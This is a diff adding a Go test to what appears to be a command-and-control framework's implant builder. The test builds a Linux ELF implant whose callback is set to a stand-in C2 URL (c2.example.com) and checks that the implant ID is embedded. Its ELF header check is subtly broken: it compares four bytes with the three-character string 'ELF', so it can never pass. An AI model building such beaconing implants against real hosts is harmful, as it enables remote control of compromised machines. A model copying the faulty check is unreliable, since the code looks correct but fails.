@@ -2,6 +2,7 @@ package shellpayload
 
 import (
 	"os"
+	"path/filepath"
 	"strings"
 	"testing"
 )
@@ -66,5 +67,30 @@ func TestGoosGoarch(t *testing.T) {
 		if osn != want[0] || arch != want[1] {
 			t.Errorf("%s: goosGoarch = (%s,%s), want %v", kind, osn, arch, want)
 		}
+	}
+}
+
+// BuildNative must not depend on the server's working directory or the repo
+// tree on disk: the implant source is embedded and built from a temp module
+// (a Docker image with only the server binary has no ./cmd/implant to reach).
+func TestBuildNativeFromForeignCwd(t *testing.T) {
+	orig, _ := os.Getwd()
+	dir := t.TempDir()
+	if err := os.Chdir(dir); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = os.Chdir(orig) })
+	spec, _ := NormalizeSpec(ImplantSpec{Kind: "elf", OS: OSLinux, Arch: "amd64",
+		Callback: "https://c2.example.com/api", ID: "cwd0001", Key: "k", Sleep: 5})
+	out := filepath.Join(dir, ImplantFilename(spec))
+	if _, err := BuildNative(spec, out); err != nil {
+		t.Fatalf("BuildNative from foreign cwd: %v", err)
+	}
+	data, err := os.ReadFile(out)
+	if err != nil || len(data) < 1<<20 || string(data[:4]) != "ELF" {
+		t.Fatalf("bad elf artifact: %v size=%d", err, len(data))
+	}
+	if !strings.Contains(string(data), "cwd0001") {
+		t.Error("implant id not embedded")
 	}
 }
